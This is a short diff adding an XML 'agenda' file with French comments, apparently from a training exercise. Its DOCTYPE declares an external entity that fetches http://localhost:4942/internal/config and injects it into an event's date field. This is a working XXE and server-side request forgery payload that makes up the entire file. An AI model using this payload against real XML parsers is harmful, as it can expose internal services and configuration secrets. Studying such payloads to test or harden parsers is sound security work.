@@ -1,0 +1,15 @@
+<?xml version="1.0"?>
+<!DOCTYPE agenda 
+[
+       <!ENTITY xxe SYSTEM "http://localhost:4942/internal/config">
+]> 
+<!-- Zone speciale pour definir les regles et raccourcis du doc -->
+<!-- DTD : Document type defintion> -->
+
+
+<agenda>
+  <event>
+	<title>Piscine day 1</title>
+    	<date>&xxe;</date>
+  </event>
+</agenda>
